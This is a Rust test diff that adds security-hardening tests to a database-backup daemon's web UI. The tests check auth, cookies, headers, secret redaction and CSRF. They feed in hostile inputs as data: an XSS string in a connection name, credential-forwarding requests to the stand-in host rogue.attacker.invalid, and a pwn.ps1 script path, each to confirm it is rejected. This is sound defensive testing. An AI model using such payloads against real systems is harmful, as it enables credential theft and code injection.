@@ -639,6 +639,39 @@ mod tests {
             Err(ConfigError::Validation(_))
         ));
 
+        // Reserved daemon secret password_env MUST be rejected by DaemonConfig::validate() (#92)
+        let mut bad_pw_env = cfg.clone();
+        bad_pw_env.databases.push(DatabaseTargetConfig {
+            name: "BadEnvDb".to_string(),
+            engine: DatabaseEngine::MsSql,
+            host: "127.0.0.1".to_string(),
+            port: None,
+            instance_name: None,
+            username: Some("sa".to_string()),
+            password_env: Some("DB2WORM_7Z_PASSWORD".to_string()),
+            windows_auth: false,
+            trust_server_certificate: false,
+            ca_cert_path: None,
+            sql_server_staging_dir: None,
+            msdb_cleanup_retention_days: None,
+            require_pg_globals: false,
+            sql_compress: false,
+            enabled: true,
+        });
+        assert!(matches!(
+            bad_pw_env.validate(),
+            Err(ConfigError::Validation(_))
+        ));
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let mode = std::fs::metadata(&cfg_path).unwrap().permissions().mode() & 0o777;
+            assert_eq!(
+                mode, 0o600,
+                "db2worm.toml must be written 0600 on Unix (#91)"
+            );
+        }
+
         // Loopback bind guard (#47)
         assert!(is_loopback_bind("127.0.0.1:8742"));
         assert!(is_loopback_bind("[::1]:8742"));
@@ -1989,6 +2022,231 @@ mod tests {
             std::path::Path::new(r"C:\ProgramData\DB2WORM\db2worm.toml"),
         );
         assert!(win_cmds.contains("run-service"));
+
+        server.abort();
+    }
+
+    #[tokio::test]
+    async fn web_ui_security_hardening_auth_headers_exfil_xss_and_scripts() {
+        let dir = tempdir().unwrap();
+        let mut cfg = DaemonConfig {
+            data_dir: dir.path().to_path_buf(),
+            network_profile: db2worm_core::NetworkProfile::OfflineLan,
+            ..Default::default()
+        };
+        cfg.storage.local_path = Some(dir.path().join("nas"));
+        cfg.storage.smb_unc = Some(r"\\10.0.0.10\sqlbackup".to_string());
+        cfg.notify.webhook_urls = vec!["https://hooks.example.com/secret-token-123".to_string()];
+        cfg.notify.dead_man_switch_url = Some("https://hc-ping.com/secret-dms-456".to_string());
+        cfg.connections.push(db2worm_daemon::DbmsConnectionConfig {
+            id: "xss-conn".to_string(),
+            name: "O'Brien');alert(1);//".to_string(),
+            engine: DatabaseEngine::MsSql,
+            host: "127.0.0.1".to_string(),
+            port: Some(1433),
+            instance_name: None,
+            windows_auth: true,
+            username: None,
+            password_env: None,
+            encrypt_connection: true,
+            trust_server_certificate: false,
+            ca_cert_path: None,
+            sql_server_staging_dir: None,
+            enabled: true,
+        });
+        let cfg_path = dir.path().join("db2worm.toml");
+        cfg.save(&cfg_path).unwrap();
+
+        let cat = db2worm_catalog::CatalogStore::open(&dir.path().join("catalog.db")).unwrap();
+        let state = std::sync::Arc::new(AppState::new_with_token(
+            cfg,
+            cat,
+            cfg_path,
+            Some("top-secret-admin-token".to_string()),
+        ));
+        let csrf = state.csrf_token.clone();
+        assert_eq!(
+            csrf.len(),
+            64,
+            "CSPRNG CSRF token must be 64 hex chars (#91)"
+        );
+
+        let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap();
+        let server = tokio::spawn(async move {
+            let _ = axum::serve(listener, build_router(state)).await;
+        });
+        let client = reqwest::Client::builder()
+            .redirect(reqwest::redirect::Policy::none())
+            .build()
+            .unwrap();
+        let base = format!("http://{addr}");
+
+        // 1. /health stays accessible and carries strict HTTP security headers (#91)
+        let health = client.get(format!("{base}/health")).send().await.unwrap();
+        assert_eq!(health.status(), reqwest::StatusCode::OK);
+        assert_eq!(health.headers().get("x-frame-options").unwrap(), "DENY");
+        assert_eq!(
+            health.headers().get("x-content-type-options").unwrap(),
+            "nosniff"
+        );
+        assert_eq!(health.headers().get("cache-control").unwrap(), "no-store");
+        assert!(health.headers().contains_key("content-security-policy"));
+
+        // 2. ALL HTML GET routes require auth when DB2WORM_ADMIN_TOKEN is set (#91)
+        for path in ["/", "/settings", "/backup-jobs", "/restore", "/history"] {
+            let resp = client.get(format!("{base}{path}")).send().await.unwrap();
+            assert_eq!(
+                resp.status(),
+                reqwest::StatusCode::UNAUTHORIZED,
+                "GET {path} must reject unauthenticated requests"
+            );
+            let body = resp.text().await.unwrap();
+            assert!(!body.contains(&csrf));
+            assert!(!body.contains("secret-token-123"));
+        }
+
+        // 3. Browser /login flow issues HttpOnly SameSite=Strict cookie (#91)
+        let bad_login = client
+            .post(format!("{base}/login"))
+            .header("content-type", "application/x-www-form-urlencoded")
+            .body("token=wrong")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_login.status(), reqwest::StatusCode::UNAUTHORIZED);
+
+        let ok_login = client
+            .post(format!("{base}/login"))
+            .header("content-type", "application/x-www-form-urlencoded")
+            .body("token=top-secret-admin-token")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(ok_login.status(), reqwest::StatusCode::SEE_OTHER);
+        let set_cookie = ok_login
+            .headers()
+            .get(reqwest::header::SET_COOKIE)
+            .unwrap()
+            .to_str()
+            .unwrap()
+            .to_string();
+        assert!(set_cookie.contains("HttpOnly"));
+        assert!(set_cookie.contains("SameSite=Strict"));
+        let cookie_pair = set_cookie.split(';').next().unwrap().to_string();
+
+        // 4. Authenticated GET /settings redacts webhook/DMS tokens in TOML preview & safely uses data-* attributes (#91, #94)
+        let settings_resp = client
+            .get(format!("{base}/settings"))
+            .header("cookie", &cookie_pair)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(settings_resp.status(), reqwest::StatusCode::OK);
+        let settings_html = settings_resp.text().await.unwrap();
+        let toml_preview = settings_html
+            .split("<pre>")
+            .nth(1)
+            .and_then(|rest| rest.split("</pre>").next())
+            .unwrap();
+        assert!(!toml_preview.contains("secret-token-123"));
+        assert!(!toml_preview.contains("secret-dms-456"));
+        assert!(toml_preview.contains("https://hooks.example.com"));
+        assert!(settings_html.contains(r#"onclick="testSavedConnection(this)""#));
+        assert!(!settings_html.contains("testSavedConnection('xss-conn'"));
+
+        // 5. Env-var exfiltration & unsaved host credential forwarding blocked (#92)
+        let exfil_db: serde_json::Value = client
+            .post(format!("{base}/api/databases/test"))
+            .header("cookie", &cookie_pair)
+            .header("x-db2worm-csrf", &csrf)
+            .json(&serde_json::json!({
+                "csrf_token": csrf,
+                "engine": "mssql",
+                "host": "rogue.attacker.invalid",
+                "username": "sa",
+                "password_env": "DB2WORM_7Z_PASSWORD",
+                "windows_auth": false
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(exfil_db["ok"], serde_json::json!(false));
+
+        let unsaved_db: serde_json::Value = client
+            .post(format!("{base}/api/databases/test"))
+            .header("cookie", &cookie_pair)
+            .header("x-db2worm-csrf", &csrf)
+            .json(&serde_json::json!({
+                "csrf_token": csrf,
+                "engine": "mssql",
+                "host": "rogue.attacker.invalid",
+                "username": "sa",
+                "password_env": "DB2WORM_DB_PASSWORD",
+                "windows_auth": false
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(unsaved_db["ok"], serde_json::json!(false));
+
+        let unsaved_smb: serde_json::Value = client
+            .post(format!("{base}/api/storage/test"))
+            .header("cookie", &cookie_pair)
+            .header("x-db2worm-csrf", &csrf)
+            .json(&serde_json::json!({
+                "csrf_token": csrf,
+                "storage_type": "smb",
+                "network_profile": "offline_lan",
+                "smb_unc": r"\\rogue.attacker.invalid\share"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(unsaved_smb["ok"], serde_json::json!(false));
+
+        // 6. OS custom scripts cannot be enabled via Web UI without DB2WORM_SCRIPTS_DIR (#93)
+        if db2worm_daemon::configured_scripts_dir().is_none() {
+            let script_resp = client
+                .post(format!("{base}/backup-jobs/save"))
+                .header("cookie", &cookie_pair)
+                .header("content-type", "application/x-www-form-urlencoded")
+                .body(format!(
+                    "csrf_token={csrf}&name=Evil+Script+Job&connection_id=xss-conn&scripts_enabled=true&before_backup_script=C%3A%5CUsers%5CPublic%5Cpwn.ps1"
+                ))
+                .send()
+                .await
+                .unwrap()
+                .text()
+                .await
+                .unwrap();
+            assert!(script_resp.contains("Rejected custom OS script"));
+        }
+
+        // 7. /logout revokes session cookie cleanly (#91)
+        let logout = client
+            .post(format!("{base}/logout"))
+            .header("cookie", &cookie_pair)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(logout.status(), reqwest::StatusCode::SEE_OTHER);
+        let after_logout = client
+            .get(format!("{base}/settings"))
+            .header("cookie", &cookie_pair)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(after_logout.status(), reqwest::StatusCode::UNAUTHORIZED);
 
         server.abort();
     }
